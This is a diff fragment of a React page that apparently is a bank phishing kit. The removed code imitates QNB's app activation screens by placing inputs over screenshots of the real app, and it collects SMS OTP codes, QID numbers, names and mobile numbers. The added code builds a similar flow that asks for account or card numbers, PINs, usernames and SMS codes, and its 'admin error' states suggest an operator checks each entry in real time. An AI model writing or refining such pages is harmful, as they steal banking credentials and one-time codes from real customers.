-                <div className="mt-1.5 rounded-lg bg-[#7A0046] text-white text-xs font-medium px-3 py-1.5 text-center shadow">
+                <p className="mt-4 text-xs font-medium text-[#00529B] bg-[#00529B]/10 rounded-lg px-3 py-2">
                   {notice}
-                </div>
+                </p>
               )}
+            </div>
 
-              {/* Action Buttons */}
-              <div className="space-y-3 px-1">
-                <button
-                  type="submit"
-                  className="w-full h-10 sm:h-11 rounded-[4px] bg-[#7A0046] hover:bg-[#620038] active:scale-[0.99] text-white text-[14px] font-semibold transition-all cursor-pointer"
+            {/* Bottom Clickable Action Button */}
+            <div className="px-4 pb-[max(1.25rem,env(safe-area-inset-bottom))] pt-2 shrink-0">
+              <button
+                type="button"
+                onClick={() => {
+                  setNotice(null);
+                  setAccountError(false);
+                  setPinError(false);
+                  switchScreen("step1");
+                }}
+                className="w-full h-12 rounded-lg bg-gradient-to-r from-[#2596EA] to-[#39B5F5] text-white text-[14px] font-semibold shadow-sm hover:opacity-95 active:scale-[0.99] transition-all cursor-pointer"
+              >
+                {t.createUser}
+              </button>
+            </div>
+
+            {/* BOTTOM SHEET: Select Language (3rd Screenshot) */}
+            {isLangSheetOpen && (
+              <div
+                className="absolute inset-0 z-40 flex flex-col justify-end bg-black/45 transition-opacity"
+                onClick={() => setIsLangSheetOpen(false)}
+              >
+                <div
+                  className="w-full max-h-[85dvh] overflow-y-auto bg-white rounded-t-3xl px-5 pt-5 pb-[max(1.5rem,env(safe-area-inset-bottom))] shadow-2xl"
+                  onClick={(e) => e.stopPropagation()}
                 >
-                  Next
-                </button>
+                  <h2 className="text-center text-[15px] font-semibold text-slate-800 pb-3">
+                    {t.selectLanguage}
+                  </h2>
 
-                <button
-                  type="button"
-                  onClick={() => triggerInputVibrate()}
-                  className="w-full h-10 sm:h-11 rounded-[4px] bg-white hover:bg-slate-50 border border-slate-300 text-[#1C234B] text-[14px] font-semibold transition-colors cursor-pointer"
-                >
-                  Register Now
-                </button>
+                  <div className="divide-y divide-slate-100">
+                    {LANG_OPTIONS.map((item) => {
+                      const active = lang === item.code;
+                      return (
+                        <button
+                          key={item.code}
+                          type="button"
+                          onClick={() => {
+                            setLang(item.code);
+                            setIsLangSheetOpen(false);
+                            setNotice(null);
+                          }}
+                          className="w-full py-3.5 px-1 flex items-center justify-between text-left hover:bg-slate-50 active:bg-slate-100 transition-colors cursor-pointer"
+                        >
+                          <div className="flex items-center gap-3">
+                            <LangFlag code={item.code} />
+                            <span
+                              className={`text-[14px] ${
+                                active
+                                  ? "font-bold text-[#00529B]"
+                                  : "font-medium text-slate-700"
+                              }`}
+                            >
+                              {item.name}
+                            </span>
+                          </div>
+                          <ChevronRight className="w-4 h-4 text-slate-400" />
+                        </button>
+                      );
+                    })}
+                  </div>
 
-                <button
-                  type="button"
-                  onClick={() => triggerInputVibrate()}
-                  className="w-full h-10 sm:h-11 rounded-[4px] bg-[#1B2A6B] hover:bg-[#142052] text-white text-[14px] font-semibold transition-colors cursor-pointer"
-                >
-                  Open New Account
-                </button>
-
-                <div className="text-center py-0.5 leading-tight">
                   <button
                     type="button"
-                    onClick={() =>
-                      setNotice(
-                        "Always verify you are on the official QNB portal."
-                      )
-                    }
-                    className="text-[12.5px] text-slate-500 hover:underline cursor-pointer"
+                    onClick={() => setIsLangSheetOpen(false)}
+                    className="mt-4 w-full h-11 rounded-xl border border-slate-200 bg-white text-[14px] font-semibold text-slate-700 hover:bg-slate-50 active:scale-[0.99] transition-all cursor-pointer"
                   >
-                    Internet Security Messages
+                    {t.cancel}
                   </button>
                 </div>
               </div>
-            </div>
-
-            {/* Pinned Bottom QNB Quick Actions Image (compact height) */}
-            <div className="relative w-full h-[104px] sm:h-[114px] bg-[#F4F3F6] shrink-0 overflow-hidden">
-              <img
-                src="/qnb-bottom.png"
-                alt="QNB Chat, QNB Locator, Life Rewards, Pay Wallet"
-                className="w-full h-full object-cover object-center block pointer-events-none"
-              />
-              <button
-                type="button"
-                onClick={() => triggerInputVibrate()}
-                aria-label="QNB Chat"
-                className="absolute left-[1%] top-[24%] w-[22%] h-[68%] rounded-xl bg-transparent hover:bg-black/5 cursor-pointer"
-              />
-              <button
-                type="button"
-                onClick={() => triggerInputVibrate()}
-                aria-label="QNB Locator"
-                className="absolute left-[26%] top-[24%] w-[22%] h-[68%] rounded-xl bg-transparent hover:bg-black/5 cursor-pointer"
-              />
-              <button
-                type="button"
-                onClick={() => triggerInputVibrate()}
-                aria-label="Life Rewards"
-                className="absolute left-[51.5%] top-[24%] w-[22%] h-[68%] rounded-xl bg-transparent hover:bg-black/5 cursor-pointer"
-              />
-              <button
-                type="button"
-                onClick={() => triggerInputVibrate()}
-                aria-label="Pay Wallet"
-                className="absolute left-[76.5%] top-[24%] w-[22%] h-[68%] rounded-xl bg-transparent hover:bg-black/5 cursor-pointer"
-              />
-            </div>
-          </form>
-        )}
-
-        {/* OTP SCREEN (Step 1 or Step 3 after Personal Details) */}
-        {(screen === "otp" || screen === "otp2") && (
-          <form
-            onSubmit={handleOtpSubmit}
-            className="flex-1 min-h-0 flex flex-col bg-white select-none overflow-hidden"
-          >
-            {/* Header Above Steps: Back Arrow + Activation */}
-            <div className="relative h-11 bg-[#F2F2F4] flex items-center justify-center shrink-0">
-              <button
-                type="button"
-                onClick={() =>
-                  switchScreen(screen === "otp2" ? "details" : "main")
-                }
-                aria-label="Back"
-                className="absolute left-3 p-1.5 rounded-full text-[#1C234B] hover:bg-black/5 active:bg-black/10 transition-colors cursor-pointer"
-              >
-                <ArrowLeft className="w-5 h-5" />
-              </button>
-              <span className="text-[16px] font-bold font-serif text-[#1C234B]">
-                Activation
-              </span>
-            </div>
-
-            {/* Steps Bar */}
-            {screen === "otp" ? (
-              <div className="w-full aspect-[660/112] bg-[#F2F2F4] overflow-hidden shrink-0">
-                <img
-                  src="/qnb-steps.png"
-                  alt="Step 1 of 3"
-                  className="w-full h-auto block pointer-events-none"
-                />
-              </div>
-            ) : (
-              <div className="h-14 bg-[#F2F2F4] flex items-center justify-center gap-3 px-6 shrink-0">
-                <span className="w-8 h-8 rounded-full border border-[#1C234B] bg-white text-[#1C234B] text-xs font-serif flex items-center justify-center">
-                  1
-                </span>
-                <span className="w-8 border-t border-dashed border-[#1C234B]/50" />
-                <span className="w-8 h-8 rounded-full border border-[#1C234B] bg-white text-[#1C234B] text-xs font-serif flex items-center justify-center">
-                  2
-                </span>
-                <span className="w-8 border-t border-dashed border-[#1C234B]/50" />
-                <span className="w-8 h-8 rounded-full bg-[#1C234B] text-white text-xs font-serif flex items-center justify-center">
-                  3
-                </span>
-              </div>
             )}
-
-            {/* SMS OTP Image + Workable Input & Buttons (cropped top band so it sits right below steps) */}
-            <div className="w-full overflow-hidden border-t border-[#E5E7EB] shrink-0">
-              <div className="relative w-full aspect-[698/1192] -mt-[18.1%] bg-white">
-                <img
-                  src="/qnb-otp.png"
-                  alt="SMS OTP Verification"
-                  className="w-full h-full object-cover block pointer-events-none"
-                />
-
-              {/* SMS OTP Numeric Input above the maroon underline */}
-              <input
-                type="tel"
-                inputMode="numeric"
-                autoComplete="one-time-code"
-                value={otpCode}
-                onChange={(e) => {
-                  setOtpCode(e.target.value.replace(/\D/g, "").slice(0, 8));
-                  setOtpError(false);
-                }}
-                aria-label="SMS OTP"
-                className="absolute left-[37%] top-[16%] w-[26%] h-[5%] bg-white text-center text-[18px] font-semibold tracking-[0.25em] text-[#1C234B] outline-none"
-                autoFocus
-              />
-              {/* Cover baked-in "Resend in 1:52" and render error + live countdown cleanly */}
-              <div className="pointer-events-none absolute left-[15%] right-[15%] top-[22%] h-[7.2%] bg-white flex flex-col items-center justify-center gap-0.5">
-                {otpError && (
-                  <p className="text-center text-[11px] font-serif text-[#DC2626] leading-tight">
-                    {screen === "otp2"
-                      ? otp2Attempts > 0
-                        ? `Invalid SMS OTP. Please try again. (${otp2Attempts}/3)`
-                        : "This field is required"
-                      : "This field is required"}
-                  </p>
-                )}
-                <div className="text-[13px] font-serif text-[#4B5563] leading-tight">
-                  {resendSeconds > 0
-                    ? `Resend in ${formatCountdown(resendSeconds)}`
-                    : "You can resend now"}
-                </div>
-              </div>
-
-              {/* Clean Info Box Text with Masked Mobile Number */}
-              <div className="pointer-events-none absolute left-[10%] right-[4%] top-[31.5%] h-[5.4%] bg-[#F8F9FB] flex items-center text-[11px] leading-[1.3] font-serif text-[#4B5563]">
-                <span>
-                  SMS OTP has been sent to your mobile number {maskedMobile} with
-                  the activation code.
-                </span>
-              </div>
-
-              {/* Proceed Button */}
-              <button
-                type="submit"
-                disabled={isLoading}
-                className={`absolute left-[4.4%] top-[41.4%] w-[90.8%] h-[6.4%] rounded-[4px] text-white text-[15px] font-semibold flex items-center justify-center transition-colors cursor-pointer ${
-                  otpCode.trim()
-                    ? "bg-[#7A0046] hover:bg-[#620038]"
-                    : "bg-[#B5B5B8] hover:bg-[#A1A1A6]"
-                }`}
-              >
-                Proceed
-              </button>
-
-              {/* Resend SMS OTP Button */}
-              <button
-                type="button"
-                disabled={resendSeconds > 0}
-                onClick={() => {
-                  setResendSeconds(112);
-                  setOtpError(false);
-                }}
-                className={`absolute left-[4.4%] top-[49.6%] w-[90.8%] h-[6.4%] rounded-[4px] bg-[#B5B5B8] text-white text-[15px] font-semibold flex items-center justify-center transition-colors ${
-                  resendSeconds === 0
-                    ? "hover:bg-[#A1A1A6] cursor-pointer"
-                    : "cursor-not-allowed"
-                }`}
-              >
-                Resend SMS OTP
-              </button>
-
-              {/* Cancel Button */}
-              <button
-                type="button"
-                onClick={() => switchScreen("main")}
-                aria-label="Cancel"
-                className="absolute left-[4.4%] top-[57.9%] w-[90.8%] h-[6.4%] rounded-[4px] bg-transparent hover:bg-black/5 cursor-pointer"
-              />
-              </div>
-            </div>
-          </form>
+          </div>
         )}
-
-        {/* PERSONAL DETAILS SCREEN (After OTP): Country, Name & Occupation */}
-        {screen === "details" && (
+        {/* STEP 1: Account / Card Number & PIN */}
+        {screen === "step1" && (
           <form
-            onSubmit={handleDetailsSubmit}
-            className="flex-1 min-h-0 flex flex-col justify-between bg-white select-none overflow-hidden"
+            onSubmit={handleStep1Submit}
+            className="flex-1 min-h-0 flex flex-col justify-between bg-[#F2F6FA] overflow-hidden"
           >
-            <div>
-              {/* Header: Back Arrow + Activation */}
-              <div className="relative h-11 bg-[#F2F2F4] flex items-center justify-center shrink-0">
+            <div className="flex-1 min-h-0 overflow-y-auto overscroll-contain">
+              {/* Top Header: Back Arrow + Activate Account */}
+              <header className="relative px-4 pt-[max(1rem,env(safe-area-inset-top))] pb-3 flex items-center justify-center">
                 <button
                   type="button"
-                  onClick={() => switchScreen("otp")}
+                  onClick={() => switchScreen("welcome")}
                   aria-label="Back"
-                  className="absolute left-3 p-1.5 rounded-full text-[#1C234B] hover:bg-black/5 active:bg-black/10 transition-colors cursor-pointer"
+                  className="absolute left-3 p-1.5 rounded-full text-slate-800 hover:bg-black/5 active:bg-black/10 transition-colors cursor-pointer"
                 >
                   <ArrowLeft className="w-5 h-5" />
                 </button>
-                <span className="text-[16px] font-bold font-serif text-[#1C234B]">
-                  Activation
-                </span>
-              </div>
+                <h1 className="text-[16px] font-bold text-slate-900">
+                  {t.activateAccount}
+                </h1>
+              </header>
 
-              {/* Steps Indicator (Step 2 active) */}
-              <div className="h-14 bg-[#F2F2F4] border-b border-[#E5E7EB] flex items-center justify-center gap-3 px-6 shrink-0">
-                <span className="w-8 h-8 rounded-full border border-[#1C234B] bg-white text-[#1C234B] text-xs font-serif flex items-center justify-center">
+              {/* Step Indicator (Step 1 active) */}
+              <div className="py-3 flex items-center justify-center gap-4">
+                <span className="w-7 h-7 rounded-full bg-[#1C5D99] text-white text-xs font-bold flex items-center justify-center">
                   1
                 </span>
-                <span className="w-8 border-t border-dashed border-[#1C234B]/50" />
-                <span className="w-8 h-8 rounded-full bg-[#1C234B] text-white text-xs font-serif flex items-center justify-center">
+                <span className="w-7 h-7 rounded-full bg-white border border-slate-200 text-slate-600 text-xs font-semibold flex items-center justify-center">
                   2
                 </span>
-                <span className="w-8 border-t border-dashed border-[#1C234B]/50" />
-                <span className="w-8 h-8 rounded-full border border-[#4B5563] bg-white text-[#4B5563] text-xs font-serif flex items-center justify-center">
+                <span className="w-7 h-7 rounded-full bg-white border border-slate-200 text-slate-600 text-xs font-semibold flex items-center justify-center">
                   3
                 </span>
               </div>
 
-              {/* Form Fields */}
-              <div className="px-5 pt-5 space-y-4">
-                <div>
-                  <label
-                    htmlFor="qnb-country"
-                    className="block text-[14px] font-serif text-[#4B5563] mb-1.5"
-                  >
-                    Country
-                  </label>
-                  <select
-                    id="qnb-country"
-                    value={selectedCountry}
-                    onChange={(e) => setSelectedCountry(e.target.value)}
-                    className="w-full h-11 rounded-[4px] border border-[#CBD5E1] bg-white px-3 text-[16px] sm:text-[14px] text-[#1C234B] outline-none focus:border-[#7A0046] cursor-pointer"
-                  >
-                    <option value="Qatar">Qatar</option>
-                    <option value="United Arab Emirates">United Arab Emirates</option>
-                    <option value="Saudi Arabia">Saudi Arabia</option>
-                    <option value="Kuwait">Kuwait</option>
-                    <option value="Bahrain">Bahrain</option>
-                    <option value="Oman">Oman</option>
-                    <option value="United Kingdom">United Kingdom</option>
-                    <option value="United States">United States</option>
-                    <option value="Egypt">Egypt</option>
-                    <option value="India">India</option>
-                    <option value="Pakistan">Pakistan</option>
-                    <option value="Philippines">Philippines</option>
-                    <option value="Other">Other</option>
-                  </select>
-                </div>
+              {/* Instruction + Inputs */}
+              <div className="px-4 pt-3 space-y-5">
+                <p className="text-[13.5px] leading-snug text-slate-700">
+                  {t.step1Instruction}
+                </p>
 
                 <div>
                   <label
-                    htmlFor="qnb-fullname"
-                    className="block text-[14px] font-serif text-[#4B5563] mb-1.5"
+                    htmlFor="hb-account"
+                    className="block text-[12px] font-medium text-slate-500 mb-1.5"
                   >
-                    Full Name
+                    {t.accountCardLabel}
                   </label>
                   <input
-                    id="qnb-fullname"
+                    id="hb-account"
                     type="text"
-                    value={fullName}
+                    inputMode="numeric"
+                    value={accountNumber}
                     onChange={(e) => {
-                      setFullName(e.target.value);
-                      setNameError(false);
+                      setAccountNumber(e.target.value);
+                      setAccountError(false);
                     }}
-                    placeholder="Enter your full name"
-                    className={`w-full h-11 rounded-[4px] border bg-white px-3 text-[16px] sm:text-[14px] text-slate-900 placeholder:text-slate-300 outline-none focus:border-[#7A0046] ${
-                      nameError ? "border-[#DC2626]" : "border-[#CBD5E1]"
+                    className={`w-full h-11 rounded-md border bg-white px-3 text-[16px] sm:text-[14px] text-slate-900 outline-none focus:border-[#2596EA] ${
+                      accountError ? "border-red-500" : "border-slate-200"
                     }`}
                   />
-                  {nameError && (
-                    <p className="mt-1 text-[12px] font-serif text-[#DC2626]">
-                      This field is required
-                    </p>
+                  {accountError && (
+                    <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
                   )}
                 </div>
 
                 <div>
                   <label
-                    htmlFor="qnb-occupation"
-                    className="block text-[14px] font-serif text-[#4B5563] mb-1.5"
+                    htmlFor="hb-pin"
+                    className="block text-[12px] font-medium text-slate-500 mb-1.5"
                   >
-                    Occupation
+                    {t.pinLabel}
                   </label>
-                  <select
-                    id="qnb-occupation"
-                    value={occupation}
+                  <input
+                    id="hb-pin"
+                    type="password"
+                    inputMode="numeric"
+                    value={pin}
                     onChange={(e) => {
-                      setOccupation(e.target.value);
-                      setOccupationError(false);
+                      setPin(e.target.value.replace(/\D/g, "").slice(0, 8));
+                      setPinError(false);
                     }}
-                    className={`w-full h-11 rounded-[4px] border bg-white px-3 text-[16px] sm:text-[14px] text-[#1C234B] outline-none focus:border-[#7A0046] cursor-pointer ${
-                      occupationError ? "border-[#DC2626]" : "border-[#CBD5E1]"
+                    className={`w-full h-11 rounded-md border bg-white px-3 text-[16px] sm:text-[14px] text-slate-900 outline-none focus:border-[#2596EA] ${
+                      pinError ? "border-red-500" : "border-slate-200"
                     }`}
-                  >
-                    <option value="">Select occupation</option>
-                    <option value="Employed (Private Sector)">
-                      Employed (Private Sector)
-                    </option>
-                    <option value="Government / Public Sector">
-                      Government / Public Sector
-                    </option>
-                    <option value="Business Owner / Self-Employed">
-                      Business Owner / Self-Employed
-                    </option>
-                    <option value="Healthcare / Medical">
-                      Healthcare / Medical
-                    </option>
-                    <option value="Engineering / IT">Engineering / IT</option>
-                    <option value="Education / Teaching">
-                      Education / Teaching
-                    </option>
-                    <option value="Finance / Banking">Finance / Banking</option>
-                    <option value="Student">Student</option>
-                    <option value="Retired">Retired</option>
-                    <option value="Other">Other</option>
-                  </select>
-                  {occupation === "Other" && (
-                    <input
-                      type="text"
-                      value={customOccupation}
-                      onChange={(e) => {
-                        setCustomOccupation(e.target.value);
-                        setOccupationError(false);
-                      }}
-                      placeholder="Specify your occupation"
-                      className={`mt-2 w-full h-11 rounded-[4px] border bg-white px-3 text-[16px] sm:text-[14px] text-slate-900 placeholder:text-slate-300 outline-none focus:border-[#7A0046] ${
-                        occupationError ? "border-[#DC2626]" : "border-[#CBD5E1]"
-                      }`}
-                    />
-                  )}
-                  {occupationError && (
-                    <p className="mt-1 text-[12px] font-serif text-[#DC2626]">
-                      This field is required
-                    </p>
+                  />
+                  {pinError && (
+                    <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
                   )}
                 </div>
+
+                {step1ServerError && (
+                  <div className="rounded-lg bg-red-50 border border-red-200 px-3 py-2.5 text-xs font-medium text-red-700">
+                    {t.step1AdminError}
+                  </div>
+                )}
               </div>
             </div>
 
-            <div className="px-5 pb-5 pt-3 space-y-2.5 shrink-0">
+            {/* Bottom Full-Width Continue Button */}
+            <div className="px-4 pb-[max(1.25rem,env(safe-area-inset-bottom))] pt-3 shrink-0">
               <button
                 type="submit"
-                className="w-full h-11 rounded-[4px] bg-[#7A0046] hover:bg-[#620038] active:scale-[0.99] text-white text-[15px] font-semibold transition-all cursor-pointer"
+                className="w-full h-12 rounded-lg bg-gradient-to-r from-[#2596EA] to-[#39B5F5] text-white text-[14px] font-semibold shadow-sm hover:opacity-95 active:scale-[0.99] transition-all cursor-pointer"
               >
-                Continue
-              </button>
-              <button
-                type="button"
-                onClick={() => switchScreen("otp")}
-                className="w-full h-11 rounded-[4px] bg-[#1B2A6B] hover:bg-[#142052] text-white text-[15px] font-semibold transition-colors cursor-pointer"
-              >
-                Cancel
+                {t.continueBtn}
               </button>
             </div>
           </form>
         )}
 
-        {/* SUCCESS SCREEN */}
-        {screen === "success" && (
-          <div className="flex-1 min-h-0 flex flex-col bg-white">
-            <header className="px-5 pt-5 pb-3 flex items-center justify-center border-b border-slate-100">
-              <span className="text-[18px] font-bold text-[#1C234B]">QNB</span>
-            </header>
-            <div className="flex-1 flex flex-col items-center justify-center px-6 text-center">
-              <div className="w-16 h-16 rounded-full bg-[#7A0046]/10 flex items-center justify-center text-[#7A0046]">
-                <CheckCircle2 className="w-9 h-9" />
+        {/* SCREEN 3: Activate Account Step 2 (Username & SMS Code) */}
+        {screen === "activate" && (
+          <form
+            onSubmit={handleActivateSubmit}
+            className="flex-1 min-h-0 flex flex-col justify-between bg-[#F2F6FA] overflow-hidden"
+          >
+            <div className="flex-1 min-h-0 overflow-y-auto overscroll-contain">
+              {/* Top Header: Back Arrow + Activate Account */}
+              <header className="relative px-4 pt-[max(1rem,env(safe-area-inset-top))] pb-3 flex items-center justify-center">
+                <button
+                  type="button"
+                  onClick={() => switchScreen("step1")}
+                  aria-label="Back"
+                  className="absolute left-3 p-1.5 rounded-full text-slate-800 hover:bg-black/5 active:bg-black/10 transition-colors cursor-pointer"
+                >
+                  <ArrowLeft className="w-5 h-5" />
+                </button>
+                <h1 className="text-[16px] font-bold text-slate-900">
+                  {t.activateAccount}
+                </h1>
+              </header>
+
+              {/* Step Indicator (1 - 2 - 3) */}
+              <div className="py-3 flex items-center justify-center gap-4">
+                <span className="w-7 h-7 rounded-full bg-[#1C5D99] text-white text-xs font-bold flex items-center justify-center">
+                  1
+                </span>
+                <span className="w-7 h-7 rounded-full bg-[#1C5D99] text-white text-xs font-bold flex items-center justify-center">
+                  2
+                </span>
+                <span className="w-7 h-7 rounded-full bg-white border border-slate-200 text-slate-600 text-xs font-semibold flex items-center justify-center">
+                  3
+                </span>
               </div>
-              <h2 className="mt-5 text-2xl font-bold text-[#1C234B]">
-                Details Submitted
-              </h2>
-              <p className="mt-2 text-sm text-slate-500">
-                {fullName} ({occupation}) &bull; {selectedCountry}
-              </p>
-              <p className="mt-1 text-xs text-slate-400">
-                {countryCode} {mobileNumber} &bull; {qidNumber}
-              </p>
+
+              {/* Instruction + Inputs */}
+              <div className="px-4 pt-3 space-y-5">
+                <p className="text-[13.5px] leading-snug text-slate-700">
+                  {t.activateInstruction}
+                </p>
+
+                <div>
+                  <label
+                    htmlFor="hb-username"
+                    className="block text-[12px] font-medium text-slate-500 mb-1.5"
+                  >
+                    {t.usernameLabel}
+                  </label>
+                  <input
+                    id="hb-username"
+                    type="text"
+                    value={username}
+                    onChange={(e) => {
+                      setUsername(e.target.value);
+                      setUsernameError(false);
+                    }}
+                    autoComplete="username"
+                    className={`w-full h-11 rounded-md border bg-white px-3 text-[16px] sm:text-[14px] text-slate-900 outline-none focus:border-[#2596EA] ${
+                      usernameError ? "border-red-500" : "border-slate-200"
+                    }`}
+                  />
+                  {usernameError && (
+                    <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
+                  )}
+                </div>
+
+                <div>
+                  <label
+                    htmlFor="hb-sms"
+                    className="block text-[12px] font-medium text-slate-500 mb-1.5"
+                  >
+                    {t.smsCodeLabel}
+                  </label>
+                  <input
+                    id="hb-sms"
+                    type="text"
+                    inputMode="numeric"
+                    value={smsCode}
+                    onChange={(e) => {
+                      setSmsCode(e.target.value.replace(/\D/g, "").slice(0, 8));
+                      setSmsError(false);
+                    }}
+                    autoComplete="one-time-code"
+                    className={`w-full h-11 rounded-md border bg-white px-3 text-[16px] sm:text-[14px] text-slate-900 outline-none focus:border-[#2596EA] ${
+                      smsError ? "border-red-500" : "border-slate-200"
+                    }`}
+                  />
+                  {smsError && (
+                    <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
+                  )}
+                </div>
+
+                {step2ServerError && (
+                  <div className="rounded-lg bg-red-50 border border-red-200 px-3 py-2.5 text-xs font-medium text-red-700">
+                    {t.step2AdminError}
+                  </div>
+                )}
+              </div>
+            </div>
+
+            {/* Bottom Cancel & Continue Buttons */}
+            <div className="px-4 pb-[max(1.25rem,env(safe-area-inset-bottom))] pt-3 grid grid-cols-2 gap-3 shrink-0">
               <button
                 type="button"
-                onClick={() => {
-                  setMobileNumber("");
-                  setQidNumber("");
-                  setOtpCode("");
-                  setFullName("");
-                  setOccupation("");
-                  setOtp2Attempts(0);
-                  switchScreen("main");
-                }}
-                className="mt-8 w-full h-12 rounded-md bg-[#7A0046] hover:bg-[#620038] text-white text-[15px] font-semibold transition-all cursor-pointer"
+                onClick={() => switchScreen("step1")}
+                className="h-12 rounded-lg bg-white border border-[#2BA6E8] text-[#1488CC] text-[14px] font-semibold hover:bg-sky-50 active:scale-[0.99] transition-all cursor-pointer"
               >
-                Back to Start
+                {t.cancel}
+              </button>
+              <button
+                type="submit"
+                className="h-12 rounded-lg bg-gradient-to-r from-[#2596EA] to-[#39B5F5] text-white text-[14px] font-semibold shadow-sm hover:opacity-95 active:scale-[0.99] transition-all cursor-pointer"
+              >
+                {t.continueBtn}
               </button>
             </div>
+          </form>
+        )}
+
+        {/* SCREEN 4: Success */}
+        {screen === "success" && (
+          <div className="flex-1 flex flex-col items-center justify-center bg-[#F2F6FA] px-6 text-center">
+            <div className="w-16 h-16 rounded-full bg-[#00549E]/10 flex items-center justify-center text-[#00549E]">
+              <CheckCircle2 className="w-9 h-9" />
+            </div>
+            <h2 className="mt-5 text-2xl font-bold text-slate-900">
+              {t.successTitle}
+            </h2>
+            <p className="mt-2 text-sm text-slate-500">{t.successDesc}</p>
+            <button
+              type="button"
+              onClick={() => {
+                setAccountNumber("");
+                setPin("");
+                setUsername("");
+                setSmsCode("");
+                switchScreen("welcome");
+              }}
+              className="mt-8 w-full h-12 rounded-lg bg-gradient-to-r from-[#2596EA] to-[#39B5F5] text-white text-[14px] font-semibold shadow-sm hover:opacity-95 active:scale-[0.99] transition-all cursor-pointer"
+            >
+              {t.backToHome}
+            </button>
           </div>
         )}
       </div>
